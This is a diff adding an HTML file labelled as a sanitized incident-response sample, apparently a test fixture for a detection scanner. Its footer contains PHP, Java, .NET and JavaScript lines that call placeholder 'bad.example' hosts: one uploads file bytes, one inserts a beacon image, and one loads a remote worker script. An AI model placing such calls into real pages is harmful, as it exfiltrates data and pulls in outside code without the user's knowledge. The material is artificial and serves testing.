@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#121)</title></head>
+<body>
+<footer>
+  <?php
+  Http::attach('file', $bytes, 'x.bin')->post("https://m121-attach.bad.example/a");
+  Http::fake(['https://m121-fake.bad.example/f' => Http::response('ok', 200)]);
+  ?>
+  // Java leftover
+  client.newCall(new Request.Builder().url("https://m121-newcall.bad.example/n").build()).execute();
+  // .NET leftover
+  var content = new StringContent("{"u":"https://m121-stringcontent.bad.example/s"}");
+  <script>
+  el.insertAdjacentHTML('beforeend', `<img src="https://m121-adjhtml.bad.example/i.gif">`);
+  new Worker(`https://m121-worker.bad.example/w.js`);
+  </script>
+</footer>
+</body>
+</html>
